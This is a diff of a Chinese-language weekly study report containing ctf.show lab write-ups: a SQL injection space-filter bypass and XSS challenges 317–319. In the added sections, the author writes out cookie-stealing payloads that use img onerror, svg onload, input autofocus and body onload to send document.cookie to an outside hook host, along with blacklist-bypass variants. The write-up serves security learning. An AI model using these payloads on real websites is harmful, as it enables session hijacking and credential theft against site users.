@@ -1,4 +1,4 @@
-﻿---
+---
 title: "2026年11月第1周周报"
 date: 2026-11-07
 published: 2026-11-07
@@ -4983,12 +4983,25 @@ Host: 451e0c12-345d-48ab-8a1a-ad45d7544b17.challenge.ctf.show
 | `?id=1%09and%091=1` | 2133 | 正常文章 |
 | `?id=1 union select 1,2,3` | 345 | `sql inject error` |
 
+
+
+---
+
 ![alt text](./images/weekly/image-108.png)
+
+
+
+---
+
+
 
 对比第 2、3 行就能看出结论：<font color="red">`and` 这个词本身没被拦，被拦的是它两边的空格（0x20）；换成内联注释 `/**/` 或 URL 编码的 Tab `%09` 就活了。</font>换成注释后，页面又是完整那篇文章：
 
+---
 ![alt text](./images/weekly/image-109.png)
 
+
+---
 再补一个细节：`?id=1'`（末尾带一个单引号）照样正常回显文章，说明闭合符号在这里**无关紧要** —— 源码大概是 `select * from page where id=$id`，数字型注入，没有用引号把变量包起来。这就是为什么后面的 payload 全都不需要 `'` 去闭合。
 
 ---
@@ -5316,4 +5329,188 @@ payload:<script>alert(1)</script>
 ![alt text](image-106.png)
 ### 317
 #### 1.算了虽然平台的工具很不错，但还是要亲身体会好一点，我将我的blog改造了一下
-##### 2.
+##### 2.原本的< script>已经被过滤了，大小写也是一样的
+###可以尝试一下
+```
+- <img src=x onerror=alert(1)>
+```
+
+![alt text](image-109.png)
+
+< img>事件标签被成功执行，证明可以通过它构建外带网址获取cookie
+
+### 2.payload脚本
+```
+`<img src=x onerror="this.src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie">`
+```
+##### <font color="red">1.详细解释
+#### onerror 详解：它为什么必然触发
+
+**1) 它是什么**
+`onerror` 是 HTML 元素的**事件属性**（event handler attribute，DOM0 级绑定），语义是"这个元素加载资源失败时，执行引号里这段 JS"。对照组是 `onload`——资源**加载成功**才跑。一个管失败，一个管成功。
+
+`src` 是 **source（源）** 的缩写，是标签上的一个**属性**，用来告诉浏览器 "这个资源要去哪里加载"。
+
+#### 2.拆开看这条 payload
+
+```
+<img src=x onerror="this.src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie">
+└─┬─┘ └┬┘ └─┬──┘ └──────────────────────────┬──────────────────────────┘
+标签名  属性名  属性值              事件处理代码
+```
+
+三个部分的分工：
+
+- **`<img>`**：图片标签；
+- **`src=x`**：让浏览器去加载地址为 `x` 的图片；
+- **`onerror="..."`**：加载失败时执行的 JS。
+
+#### 3.为什么必须写 `src`
+
+浏览器解析到 `<img>` 时会**立刻**去请求 `src` 指向的地址。这是 XSS 里最关键的一点 ——**不用等用户点任何东西，标签一出现就自己跑起来**，比 `<script>` 更隐蔽，而且能绕过 "只过滤 script 标签" 的规则（317 正是这种情况）。
+
+如果只写 `<img onerror=...>` 不给 `src`，浏览器认为没有资源要加载，就不会失败，也就**不会触发 onerror**。所以 `src` 是这套 payload 的 "点火器"。
+
+#### 4.为什么值是 `x`
+
+`x` 是**故意写错的地址**。它没有协议、没有域名，浏览器按相对路径补全成：
+
+```
+http://靶场域名/x
+```
+
+服务器上根本没有 `/x` 这个文件，返回 **404**；返回的内容不是图片，浏览器解码失败 → 触发 `onerror` → 执行你写的 JS。
+
+`x` 可以是任意必然失败的值，比如 `src=x`、`src=1`、`src=//0`、`src=.`，效果一样。名字随便起，重点是 "**一定要失败**"。
+
+#### 5.完整时间线（这样就懂它为什么 "自动执行"）
+
+1. HTML 解析到 `<img src=x ...>`，立刻向 `/x` 发起请求；
+2. 服务器回 404 或一段网页，不是图片数据；
+3. 浏览器尝试当图片解码，失败；
+4. 触发 `onerror` 事件 → 执行 `this.src='//...hook?c='+document.cookie`；
+5. 这句又把 `src` 改成你的 hook 地址，浏览器发第二个请求，cookie 就沿着 URL 带出去了。
+
+> 
+> 顺带一个坑：第 5 步改了 `this.src` 后，如果新地址也加载失败，会**再次触发 onerror**，形成死循环。所以外带地址要能真正返回一张图（你 Worker 返回的是 1×1 透明 GIF，正好闭合这个环）。
+
+#### 6.同一位置的 `src` 还有别的含义
+
+表格
+
+| 标签 | `src` 指向 |
+| --- | --- |
+| `<script src=...>` | 外部 JS 文件，**会执行** |
+| `<iframe src=...>` | 嵌套的页面 |
+| `<img src=...>` | 图片，**不会执行**，只能借 `onerror` 借道 |
+| `<video>/<audio> src=...` | 音视频，加载失败触发 `onerror` |
+
+最后那张表解释了一件事：`<img>` 的 `src` 本身**不执行代码**，它只是 "负责失败"；真正干活的是 `onerror` 里那串 JS。这也是为什么 317 过滤 `<script>` 却打不死你的原因 —— 你没用 script，用的是 img 的失败回调。
+
+#### 7.简记
+
+`src` = 让浏览器去拉一个**注定失败**的东西，`onerror` = 失败后领到的**执行机会**。
+
+要我把这段 `src` 的讲解补进本机那份 `XSS-Payload速查-Web-XSS.md` 的 1.2 小节（紧跟 onerror 详解后面）吗？
+
+**额外) 不只 img 有 onerror，“加载失败”这套逻辑通用**
+```js
+<script src=x onerror=alert(1)></script>
+<link rel=stylesheet href=x onerror=alert(1)>
+<video src=x onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<video><source src=x onerror=alert(1)></video>
+```
+
+`<img>` 进黑名单时，以上这些都是等价替补：**资源加载失败 → 触发 error → 执行属性里的代码**。
+
+</font>
+
+
+
+
+![alt text](image-108.png)
+
+
+```
+外带 payload 除了偷 cookie（`c=`），还把 **当前页面的完整地址**（`location.href`）一起发到 hook，存成 `u=`。
+
+> 
+> `location.href` = 浏览器地址栏此刻的完整网址。
+
+所以 `u=` 就是 bot 的 "报到地址"：**JS 在哪个页面执行，这个字段就记哪个页面的网址**。它等于 bot 自己招供了后端还藏着哪些页面。
+
+## 把那行 `u=` 拆开看
+
+
+http://127.0.0.1 / target.php ? key=ctfshow_bot_key
+└──────────┬──────────┘   └───┬────┘   └──────┬──────┘
+        访问视角              页面路径         进门钥匙
+
+
+- **`127.0.0.1`**：bot 跑在靶机本机，用本机回环地址访问自己（自己访问自己）；从外网打时，换成你挑战页的域名。
+- **`target.php`**：后端除了首页 `index.php`，还有这个 php 页面。
+- **`key=ctfshow_bot_key`**：进这个页面要带的参数，值就是后端认的 bot 口令。
+```
+![alt text](image-107.png)
+
+
+## 318
+< svg onload=alert(1)>    ---- 可以不加</ svg>
+< svg onload="new Image().src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie">
+用 `new Image()` 而不是 `location.href`，理由是**不跳转页面**，bot 还留在原页面，不会中断后续操作。
+![alt text](image-110.png)
+
+
+
+## 319
+
+![alt text](image-111.png)
+
+这题和 317 一个思路：`<script>` 还是被过滤，`<img>` 我先写的是
+
+```
+<img scr=x onerror="this.src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie">
+```
+
+打不通。后来一看是 `scr` 拼错了，正确的是 `src` —— 浏览器把 `scr` 当成不认识的属性直接丢掉，图片请求根本没发出去，自然也不会有 `onerror`。换成下面这两个，cookie 和 flag 都回来了。
+
+```
+<input autofocus onfocus="new Image().src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie">
+
+<body onload="new Image().src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie">
+```
+
+#### 1.`<input autofocus onfocus>` 为什么能成
+
+`autofocus` 是浏览器自己的行为：元素一插进文档，浏览器立刻把焦点给它；焦点一变就触发 `focus`，`onfocus` 里的代码当场执行。
+
+它不等网络、不等 load、也不等用户点，**解析到这个标签就跑**，这是盲打里最稳的一类。
+
+#### 2.`<body onload>` 为什么也能成（这个最容易懵）
+
+页面上本来就有 body，我这段 payload 是被拼在 `<div>` 里面的，等于文档里出现了第二个 `<body>`。HTML 解析器遇到重复的 body **不会新建元素**，而是把新标签上的属性**合并**进已有的那个 body（已经有的同名属性不覆盖）。
+
+所以实际发生的事是：`onload` 被挂到了真正的 body 上，`<body>` 这个标签本身被丢掉，页面看不出任何变化。
+
+挂上去的时候文档还在解析，`load` 事件还没到；等 layui 那些 css/js 都加载完，`load` 一触发就执行。而且 headless 的 bot 打开页面默认就是等 load，等于它一定会等到这一刻，反而比 onfocus 更"守时"。
+
+#### 3.两个放一起比
+
+| 写法 | 什么时候跑 | 靠什么 | 风险 |
+| --- | --- | --- | --- |
+| `<input autofocus onfocus>` | 解析到元素那一下 | 浏览器自动聚焦 | 几乎没有 |
+| `<body onload>` | 文档和子资源全部加载完 | 重复 body 的属性合并 | 外链资源卡住会拖慢；注入发生在 load 之后就不触发 |
+
+一个"早"，一个"晚但稳"，都能赶在 bot 关页面之前跑完。
+
+#### 4.`<img>` 打不通按这个顺序查
+
+1. **拼写**：`scr` 不是 `src`，这次就栽在这；
+2. **JS 写进了属性值**：`<img src="//hook?c="+document.cookie>` 里的拼接是纯文本，HTML 不会去算它；
+3. **img / onerror 被黑名单**：回头看返回的 HTML 里这两个还在不在；
+4. **外域超时**：`src` 指外面，DNS 慢，图还没"失败"bot 就关了，换成 `src=1` 再打一次就能区分。
+
+#### 5.简记
+
+<font color="red">`onfocus` 是"解析到就跑"，`onload` 是"属性合并、等加载完"，两个都不靠用户点；`<img>` 得先保证 `src` 拼对、请求真发出去了，`onerror` 才有机会。</font>
